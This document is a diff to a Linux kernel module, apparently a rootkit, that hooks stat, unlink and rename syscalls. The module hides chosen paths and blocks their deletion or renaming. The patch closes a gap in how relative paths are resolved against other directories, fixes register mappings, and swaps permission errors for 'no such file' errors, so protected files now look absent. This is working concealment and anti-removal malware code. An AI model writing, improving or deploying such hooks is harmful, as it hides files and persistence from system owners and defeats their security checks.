@@ -40,8 +40,8 @@ static notrace bool basename_contains_pattern(const char *path, const char *patt
 /* Resolve any user path (absolute, relative, with //, /./, /../ or symlink
  * components) to its canonical absolute form. Returns false when the path
  * does not exist yet, in which case callers keep the raw string (creation). */
-notrace noinline bool nch_canon_path(const char __user *upath, char *buf,
-                                     size_t bufsz)
+notrace noinline bool nch_canon_path(int dfd, const char __user *upath,
+                                     char *buf, size_t bufsz)
 {
     struct path path;
     char *tmp;
@@ -49,7 +49,7 @@ notrace noinline bool nch_canon_path(const char __user *upath, char *buf,
 
     if (!upath || !buf || bufsz == 0)
         return false;
-    if (user_path_at(AT_FDCWD, upath, LOOKUP_FOLLOW, &path) != 0)
+    if (user_path_at(dfd, upath, LOOKUP_FOLLOW, &path) != 0)
         return false;
     tmp = __getname();
     if (tmp) {
@@ -165,7 +165,7 @@ static notrace bool hide_path_str(const char *buf)
 }
 
 notrace noinline
-bool should_hide_path(const char __user *pathname)
+bool should_hide_path_at(int dfd, const char __user *pathname)
 {
     char *buf, *canon;
     long copied;
@@ -191,13 +191,18 @@ bool should_hide_path(const char __user *pathname)
     if (!ret) {
         canon = __getname();
         if (canon) {
-            if (nch_canon_path(pathname, canon, PATH_MAX))
+            if (nch_canon_path(dfd, pathname, canon, PATH_MAX))
                 ret = hide_path_str(canon);
             __putname(canon);
         }
     }
     __putname(buf);
     return ret;
+}
+
+notrace noinline bool should_hide_path(const char __user *pathname)
+{
+    return should_hide_path_at(AT_FDCWD, pathname);
 }
 
 /*
@@ -480,10 +485,11 @@ static asmlinkage long (*real_sys_newlstat32)(const struct pt_regs *);
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,11,0)
 static notrace asmlinkage long hooked_sys_statx(const struct pt_regs *regs)
 {
+    int dfd = (int)regs->di;
     const char __user *pathname = (const char __user *)regs->si;
     long ret;
 
-    if (should_hide_path(pathname))
+    if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
 
     ret = real_sys_statx(regs);
@@ -504,10 +510,11 @@ static notrace asmlinkage long hooked_sys_statx(const struct pt_regs *regs)
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,11,0)
 static notrace asmlinkage long hooked_sys_statx32(const struct pt_regs *regs)
 {
+    int dfd = (int)regs->bx;
     const char __user *pathname = (const char __user *)regs->cx;
     long ret;
 
-    if (should_hide_path(pathname))
+    if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
 
     ret = real_sys_statx32(regs);
@@ -686,10 +693,11 @@ static asmlinkage long (*real_sys_newfstatat)(const struct pt_regs *);
 
 static notrace asmlinkage long hooked_sys_newfstatat(const struct pt_regs *regs)
 {
+    int dfd = (int)regs->di;
     const char __user *pathname = (const char __user *)regs->si;
     long ret;
 
-    if (should_hide_path(pathname))
+    if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
 
     ret = real_sys_newfstatat(regs);
@@ -709,10 +717,11 @@ static asmlinkage long (*real_sys_newfstatat32)(const struct pt_regs *);
 
 static notrace asmlinkage long hooked_sys_newfstatat32(const struct pt_regs *regs)
 {
+    int dfd = (int)regs->bx;
     const char __user *pathname = (const char __user *)regs->cx;
     long ret;
 
-    if (should_hide_path(pathname))
+    if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
 
     ret = real_sys_newfstatat32(regs);
@@ -881,7 +890,7 @@ static notrace bool unlink_str_protected(const char *buf)
     return ret;
 }
 
-notrace noinline bool unlink_path_is_protected(const char __user *upath)
+notrace noinline bool unlink_path_is_protected_at(int dfd, const char __user *upath)
 {
     char *buf, *canon;
     bool ret;
@@ -906,7 +915,7 @@ notrace noinline bool unlink_path_is_protected(const char __user *upath)
     if (!ret) {
         canon = __getname();
         if (canon) {
-            if (nch_canon_path(upath, canon, PATH_MAX))
+            if (nch_canon_path(dfd, upath, canon, PATH_MAX))
                 ret = unlink_str_protected(canon);
             __putname(canon);
         }
@@ -915,12 +924,18 @@ notrace noinline bool unlink_path_is_protected(const char __user *upath)
     return ret;
 }
 
+notrace noinline bool unlink_path_is_protected(const char __user *upath)
+{
+    return unlink_path_is_protected_at(AT_FDCWD, upath);
+}
+
 static notrace asmlinkage long hooked_sys_unlinkat(const struct pt_regs *regs)
 {
+    int dfd = (int)regs->di;
     const char __user *upath = (const char __user *)regs->si;
 
-    if (unlink_path_is_protected(upath))
-        return -EPERM;
+    if (unlink_path_is_protected_at(dfd, upath))
+        return -ENOENT;
     return real_sys_unlinkat(regs);
 }
 
@@ -951,11 +966,14 @@ static notrace asmlinkage long hooked_sys_rename(const struct pt_regs *regs)
 
 static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
 {
-    const char __user *oldp = (const char __user *)regs->dx;
+    int olddfd = (int)regs->di;
+    const char __user *oldp = (const char __user *)regs->si;
+    int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
 
-    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
-        return -EPERM;
+    if (unlink_path_is_protected_at(olddfd, oldp) ||
+        unlink_path_is_protected_at(newdfd, newp))
+        return -ENOENT;
     return real_sys_renameat2(regs);
 }
 
@@ -964,10 +982,11 @@ static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
  * ia32 syscall ABI: ebx=arg1, ecx=arg2, edx=arg3, esi=arg4, edi=arg5. */
 static notrace asmlinkage long hooked_sys_unlinkat32(const struct pt_regs *regs)
 {
-    const char __user *upath = (const char __user *)regs->bx;
+    int dfd = (int)regs->bx;
+    const char __user *upath = (const char __user *)regs->cx;
 
-    if (unlink_path_is_protected(upath))
-        return -EPERM;
+    if (unlink_path_is_protected_at(dfd, upath))
+        return -ENOENT;
     return real_sys_unlinkat32(regs);
 }
 
@@ -993,11 +1012,14 @@ static notrace asmlinkage long hooked_sys_rename32(const struct pt_regs *regs)
 static notrace asmlinkage long hooked_sys_renameat232(const struct pt_regs *regs)
 {
     /* renameat2(olddfd=ebx, oldpath=ecx, newdfd=edx, newpath=esi, flags=edi) */
+    int olddfd = (int)regs->bx;
     const char __user *oldp = (const char __user *)regs->cx;
+    int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->si;
 
-    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
-        return -EPERM;
+    if (unlink_path_is_protected_at(olddfd, oldp) ||
+        unlink_path_is_protected_at(newdfd, newp))
+        return -ENOENT;
     return real_sys_renameat232(regs);
 }
 
